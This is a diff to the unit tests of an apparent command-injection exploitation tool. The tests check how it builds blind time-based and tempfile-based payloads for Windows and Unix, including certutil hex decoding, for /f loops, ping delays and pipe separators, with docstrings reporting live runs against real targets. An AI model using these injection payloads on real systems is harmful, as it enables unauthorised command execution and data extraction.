@@ -1415,12 +1415,13 @@ class BooleanThroughAPipe(unittest.TestCase):
 
   def test_the_status_is_not_closed_away(self):
     """
-    'terminate_payload' ends a binary separator on a no-operation, whose status is the pipeline's.
+    'terminate_payload' ends a binary separator on a command of its own, whose status is the pipeline's.
     """
     payloads = self._stage(False)
     for name, payload in self._built(payloads):
-      self.assertFalse(payload.rstrip().endswith("|" + settings.NO_OPERATION),
-                       name + " ends on the no-operation, discarding the answer")
+      for closing in (settings.NO_OPERATION, settings.PIPE_DRAIN):
+        self.assertFalse(payload.rstrip().endswith("|" + closing),
+                         name + " ends on " + repr(closing) + ", discarding the answer")
 
   def test_the_printed_answer_is_taken_from_the_marker(self):
     payloads = self._stage(True)
@@ -1596,16 +1597,14 @@ class TheWindowsTimeBasedCharOracleReadsThroughCertutil(unittest.TestCase):
   """
   Proved live against a real Windows target: 'certutil -encodehex' never passes a raw caret
   through a cmd.exe variable, where 'set' corrupts one every time - see
-  checks.windows_hex_byte_probe(). Proved under '&', '&&', '|' and '||', each measured live with
-  a clean, repeated delay/no-delay separation - '||' needed a base value ("a b c") that makes
-  the target's own command fail first, since an ordinary one here always succeeds and a '||'
-  payload never runs at all after one that does. The empty separator covers every value
-  'windows_separator()' can return, so PowerShell is never reached from here any more - but it
-  could not be measured the same way: this sink takes the whole field as a single argument, with
-  no shape for "no separator" to inject through at all. It rests on 'windows_tail()' already
-  treating it the identical way for the PowerShell payload it replaces, not on a live run.
+  checks.windows_hex_byte_probe(). Measured live under '&', '&&', '|' and '||' with a clean,
+  repeated delay/no-delay separation - '||' needed a base value ("a b c") that makes the target's
+  own command fail first. The '&' family chains its stages with '&'; the pipe family runs the same
+  stages through nested loops and reads the byte as a token, never through 'set'. The empty
+  separator could not be measured the same way: this sink takes the whole field as one argument.
   """
-  CERTUTIL_SEPARATORS = ("&", "&&", "|", "||", "")
+  AMPERSAND_FAMILY = ("&", "&&", "")
+  PIPE_FAMILY = ("|", "||")
 
   def setUp(self):
     self.was = settings.TARGET_OS
@@ -1614,31 +1613,35 @@ class TheWindowsTimeBasedCharOracleReadsThroughCertutil(unittest.TestCase):
   def tearDown(self):
     settings.TARGET_OS = self.was
 
-  def test_every_separator_reads_through_certutil_not_powershell(self):
+  def _char(self, separator, position=1, ordinal=0x4c, operator="-le", cmd="ver"):
     from src.core.techniques.time_based import tb_payloads
-    for separator in self.CERTUTIL_SEPARATORS:
-      payload = tb_payloads.get_char(separator, "ver", 1, 0x4c, 5, "GET")
+    return tb_payloads.get_char(separator, cmd, position, ordinal, 5, "GET", operator=operator)
+
+  def test_every_separator_reads_through_certutil_not_powershell(self):
+    for separator in self.AMPERSAND_FAMILY + self.PIPE_FAMILY:
+      payload = self._char(separator)
       self.assertIn("certutil", payload, repr(separator))
       self.assertNotIn("powershell", payload, repr(separator))
 
   def test_the_byte_is_never_held_in_a_variable_raw(self):
     """
-    What 'set' captures is always two hex digits read off the encoded file - never the command's
-    own output - so a caret in that output has nothing of itself left for 'set' to corrupt.
+    What 'set' captures in the '&' family is always two hex digits read off the encoded file, and
+    the pipe family holds nothing in a variable at all - the token is compared where it is read.
     """
-    from src.core.techniques.time_based import tb_payloads
-    for separator in self.CERTUTIL_SEPARATORS:
-      payload = tb_payloads.get_char(separator, "ver", 1, 0x4c, 5, "GET")
+    for separator in self.AMPERSAND_FAMILY:
+      payload = self._char(separator)
       self.assertIn("-encodehex", payload, repr(separator))
       self.assertRegex(payload, r"do set \w+=%a", repr(separator))
       self.assertNotIn("set \"", payload, repr(separator))
+    for separator in self.PIPE_FAMILY:
+      payload = self._char(separator)
+      self.assertIn("-encodehex", payload, repr(separator))
+      self.assertNotIn(" set ", payload, repr(separator))
 
   def test_the_comparison_is_the_two_digit_hex_form(self):
-    from src.core.techniques.time_based import tb_payloads
-    payload = tb_payloads.get_char("&", "ver", 1, 0x5e, 5, "GET", operator="-le")
-    self.assertIn(" GEQ 5e ", payload)
-    payload = tb_payloads.get_char("&", "ver", 1, 0x5e, 5, "GET", operator="-ge")
-    self.assertIn(" EQU 5e ", payload)
+    for separator in ("&", "|"):
+      self.assertIn(" GEQ 5e ", self._char(separator, ordinal=0x5e, operator="-le"), repr(separator))
+      self.assertIn(" EQU 5e ", self._char(separator, ordinal=0x5e, operator="-ge"), repr(separator))
 
   def test_the_position_within_the_first_sixteen_bytes_carries_no_skip_clause(self):
     """
@@ -1646,9 +1649,7 @@ class TheWindowsTimeBasedCharOracleReadsThroughCertutil(unittest.TestCase):
     /f' clause on it, confirmed live (the loop's own 'do' never runs, not even once). Left out
     entirely for a position on the first line, where the default already starts there.
     """
-    from src.core.techniques.time_based import tb_payloads
-    payload = tb_payloads.get_char("&", "ver", 1, 0x4c, 5, "GET")
-    self.assertNotIn("skip=0", payload)
+    payload = self._char("&")
     self.assertNotIn("skip=", payload)
     self.assertIn(":~0,2%", payload)
 
@@ -1657,43 +1658,117 @@ class TheWindowsTimeBasedCharOracleReadsThroughCertutil(unittest.TestCase):
     'certutil -encodehex' puts an extra space between the 8th and 9th byte of every line it
     writes - verified live - so the stride past that point is one character more than before it.
     """
-    from src.core.techniques.time_based import tb_payloads
-    payload = tb_payloads.get_char("&", "ver", 8, 0x4c, 5, "GET")
-    self.assertIn(":~21,2%", payload)
-    payload = tb_payloads.get_char("&", "ver", 9, 0x4c, 5, "GET")
-    self.assertIn(":~25,2%", payload)
+    self.assertIn(":~21,2%", self._char("&", position=8))
+    self.assertIn(":~25,2%", self._char("&", position=9))
 
   def test_a_position_past_the_first_line_skips_to_its_own(self):
-    from src.core.techniques.time_based import tb_payloads
-    payload = tb_payloads.get_char("&", "ver", 17, 0x4c, 5, "GET")
+    payload = self._char("&", position=17)
     self.assertIn("skip=1", payload)
     self.assertIn(":~0,2%", payload)
 
-  def test_no_second_for_f_is_nested_inside_another_ones_own_command_clause(self):
-    """
-    That nesting is what stops the inner one running at all on a real target - see
-    checks.windows_hex_byte_probe()'s own note - so this stays one chain of top-level statements,
-    never a 'for /f' built as the 'cmd' argument of 'windows_probe()'.
-    """
-    from src.core.techniques.time_based import tb_payloads
-    for separator in self.CERTUTIL_SEPARATORS:
-      payload = tb_payloads.get_char(separator, "ver", 1, 0x4c, 5, "GET")
-      self.assertEqual(payload.count("for /f"), 2, repr(separator))
+  def test_the_ampersand_family_stays_one_chain_of_top_level_statements(self):
+    for separator in self.AMPERSAND_FAMILY:
+      self.assertEqual(self._char(separator).count("for /f"), 2, repr(separator))
 
   def test_only_the_leading_separator_is_the_one_under_test(self):
     """
-    Everything from the first bare '&' on is unconditional - a pipe's right side is one command,
-    and '&&' only gates whether that first stage runs at all - so every internal join past the
-    leading separator is the plain, unconditional '&', not the separator being tested. It appears
-    exactly twice: once leading, once in the closing tail ('windows_tail') - never in between.
+    Every internal join past the leading separator is its family's plain one - '&' for '&&', a pipe
+    for '|' and '||' - and the separator itself appears only leading and in the closing tail.
     """
-    from src.core.techniques.time_based import tb_payloads
     for separator in ("&&", "|", "||"):
-      payload = tb_payloads.get_char(separator, "ver", 1, 0x4c, 5, "GET")
+      payload = self._char(separator)
       self.assertTrue(payload.startswith(separator), repr(separator))
       self.assertTrue(payload.endswith(separator + "rem "), repr(separator))
       middle = payload[len(separator):-len(separator + "rem ")]
-      self.assertNotIn(separator, middle, repr(separator) + " reused internally: " + middle)
+      if separator == "&&":
+        self.assertNotIn(separator, middle, repr(separator) + " reused internally: " + middle)
+      else:
+        self.assertNotIn("&", middle, repr(separator) + " chains with '&': " + middle)
+        self.assertNotIn("||", middle, repr(separator) + " reused internally: " + middle)
+
+
+class TheWindowsPipeFamilyRunsItsStagesOnAPipe(unittest.TestCase):
+  """
+  Measured live against a real Windows target under '|' and '||': a nested 'for /f' runs once per
+  line its command prints, so each stage is piped into an 'echo' to hand over exactly one; the
+  command reaches the target in hex inside a batch file that runs it once, unparsed; and the byte
+  is picked by the offset 'certutil' writes in front of each line, since 'skip=' reads every line
+  after the one it starts on. Twelve commands - operators, quotes, brackets, carets, '%' - came
+  back byte for byte as the '&' family writes them, and true/false delays separated cleanly.
+  """
+  def setUp(self):
+    self.was = settings.TARGET_OS
+    settings.TARGET_OS = settings.OS.WINDOWS
+
+  def tearDown(self):
+    settings.TARGET_OS = self.was
+
+  def _built(self, separator, cmd="whoami"):
+    from src.core.techniques.time_based import tb_payloads
+    from src.core.techniques.tempfile_based import tfb_payloads
+    built = {
+      "tb.get_char": tb_payloads.get_char(separator, cmd, 1, 0x4c, 5, "GET"),
+      "tfb.decision": tfb_payloads.decision(separator, 6, "MARKER", "out.txt", 5, "GET"),
+      "tfb.decision_alter_interpreter": tfb_payloads.decision_alter_interpreter(separator, 6, "MARKER", "out.txt", 5, "GET"),
+      "tfb.cmd_execution": tfb_payloads.cmd_execution(separator, cmd, 6, "out.txt", 5, "GET"),
+      "tfb.cmd_execution_alter_interpreter": tfb_payloads.cmd_execution_alter_interpreter(separator, cmd, 6, "out.txt", 5, "GET"),
+    }
+    if separator == "||":
+      built["tfb.oracle_decision"] = tfb_payloads.oracle_decision(separator, "MARKER", 6, "out.txt")
+    return built
+
+  def _carried(self, payload):
+    import binascii
+    hexed = re.search(r"echo ([0-9a-f]+)>", payload).group(1)
+    return binascii.unhexlify(hexed).decode("utf8")
+
+  def test_no_stage_reaches_for_the_ampersand(self):
+    for separator in ("|", "||"):
+      for name, payload in self._built(separator).items():
+        self.assertTrue(payload, name)
+        self.assertNotIn("&", payload, name + " under " + repr(separator))
+        self.assertTrue(payload.startswith(separator) and payload.endswith(separator + "rem "), name)
+
+  def test_every_stage_hands_the_next_one_a_line(self):
+    for separator in ("|", "||"):
+      for name, payload in self._built(separator).items():
+        stages = re.findall(r"for /f %z in \('cmd /c \"(.*?)\|echo \.\"'\) do ", payload)
+        self.assertGreaterEqual(len(stages), 3, name)
+        # A double quote inside a stage would close the quoting that keeps its operators away from the outer parse.
+        for stage in stages:
+          self.assertNotIn("\"", stage, name)
+
+  def test_the_command_is_carried_exactly_and_run_once(self):
+    for cmd in ("whoami", "echo A&echo B", "echo \"a&b\"", "echo (x)", "echo %USERNAME%", "echo a^^b",
+                "powershell.exe -NoProfile -InputFormat none write-host ($PSVersionTable.PSVersion.ToString(2))"):
+      batch = self._carried(self._built("|", cmd)["tb.get_char"])
+      lines = batch.split("\r\n")
+      self.assertEqual(cmd, lines[2], repr(cmd))
+      self.assertIn("skip=2", lines[0])
+      self.assertIn("@cmd /c %%x", lines[0])
+      self.assertEqual("@exit /b", lines[1])
+
+  def test_the_stages_run_in_order(self):
+    payload = self._built("|")["tb.get_char"]
+    order = [payload.index(_) for _ in ("echo ", "-decodehex", ".cmd>", "-encodehex", "tokens=1,")]
+    self.assertEqual(sorted(order), order)
+
+  def test_the_byte_is_picked_by_its_line_offset(self):
+    from src.core.techniques.time_based import tb_payloads
+    for position, tokens, offset in ((1, 2, "0000"), (16, 17, "0000"), (17, 2, "0010"), (33, 2, "0020"), (40, 9, "0020")):
+      payload = tb_payloads.get_char("|", "whoami", position, 0x4c, 5, "GET")
+      self.assertIn("\"tokens=1," + str(tokens) + "\"", payload, str(position))
+      self.assertIn("if %b EQU " + offset + " if %c GEQ 4c ", payload, str(position))
+      self.assertNotIn("skip=", payload.split("-encodehex")[-1], str(position))
+      self.assertIn(" 10 >nul", payload)
+
+  def test_the_ampersand_family_is_built_as_before(self):
+    from src.core.techniques.tempfile_based import tfb_payloads
+    read = "powershell.exe -InputFormat none write-host ([Text.Encoding]::UTF8.GetBytes(" + tfb_payloads.windows_file_text("out.txt") + ")).length"
+    for separator in ("&", "&&", ""):
+      self.assertEqual(separator + "powershell.exe Set-Content out.txt 'MARKER'&" +
+                       "for /f \"tokens=* eol=\" %i in ('cmd /c \"" + read + "\"') do cmd /c if %i EQU 6 ping -n 6 127.0.0.1 >nul&rem ",
+                       tfb_payloads.decision(separator, 6, "MARKER", "out.txt", 5, "GET"), repr(separator))
 
 
 class TheTempfileBasedCharOracleReadsThroughForF(unittest.TestCase):
@@ -2285,3 +2360,58 @@ class AnOutputSentOverOpensslSaysItsLengthInBytes(unittest.TestCase):
       length = re.search(br"Content-Length: (\d+)", head)
       self.assertEqual((shell, 9), (shell, len(body)))
       self.assertEqual((shell, len(body)), (shell, int(length.group(1))))
+
+
+class APipeIsClosedOnACommandThatOutlastsIt(unittest.TestCase):
+  """
+  A shell need only wait for the last command of a pipeline, and ksh waits for nothing else: closed
+  on ':', a delay or a request behind the pipe was still running when the shell returned to a caller
+  that reads only its standard output. Closed on a 'cat' that reads the pipe to its end, with what the
+  target appends left to a ':' behind '||', every shell waits.
+  """
+  SHELLS = ("/bin/sh", "/bin/bash", "/bin/dash", "/bin/ksh", "/bin/zsh")
+
+  def setUp(self):
+    self.was = settings.TARGET_OS, settings.CUSTOM_INJECTION_MARKER
+    settings.TARGET_OS, settings.CUSTOM_INJECTION_MARKER = settings.OS.UNIX, False
+
+  def tearDown(self):
+    settings.TARGET_OS, settings.CUSTOM_INJECTION_MARKER = self.was
+
+  def _elapsed(self, shell, command):
+    import time
+    argv = [shell, "--emulate", "sh", "-c", command] if shell.endswith("zsh") else [shell, "-c", command]
+    started = time.time()
+    subprocess.run(argv, stdout=subprocess.PIPE, stderr=subprocess.DEVNULL, timeout=30)
+    return time.time() - started
+
+  def _shells(self, names=None):
+    shells = [_ for _ in self.SHELLS if os.path.exists(_) and (names is None or _ in names)]
+    if not shells:
+      self.skipTest("no POSIX shell to run the payload with")
+    return shells
+
+  def test_only_the_pipe_ends_on_the_drain(self):
+    from src.core.controller import checks
+    self.assertEqual("x|" + settings.PIPE_DRAIN, checks.terminate_payload("x", "|"))
+    self.assertEqual("x&&" + settings.NO_OPERATION, checks.terminate_payload("x", "&&"))
+    self.assertEqual("x||" + settings.NO_OPERATION, checks.terminate_payload("x", "||"))
+    self.assertEqual("x;", checks.terminate_payload("x", ";"))
+    self.assertEqual("x", checks.terminate_payload("x", "|", keep_output=True))
+    # A filter on '-' or on spaces must not meet anything the payload itself did not need.
+    self.assertNotIn("-", settings.PIPE_DRAIN)
+    self.assertNotIn(" ", settings.PIPE_DRAIN)
+
+  def test_the_drain_outlasts_the_pipe_whatever_the_target_appends(self):
+    for shell in self._shells():
+      for remainder in ("", " -c 1", " foo bar", " >/dev/null"):
+        elapsed = self._elapsed(shell, "sleep 0.2|" + settings.PIPE_DRAIN + remainder)
+        self.assertGreaterEqual(elapsed, 0.15, shell + " returned early with " + repr(remainder))
+
+  def test_a_delay_behind_the_pipe_is_seen_on_every_shell(self):
+    from src.core.techniques.time_based import tb_payloads
+    for shell in self._shells(("/bin/sh", "/bin/ksh")):
+      holds = self._elapsed(shell, "echo x" + tb_payloads.decision("|", "abcd", 4, 1, "GET"))
+      fails = self._elapsed(shell, "echo x" + tb_payloads.decision("|", "abcd", 5, 1, "GET"))
+      self.assertGreaterEqual(holds, 0.9, shell)
+      self.assertLess(fails, 0.5, shell)
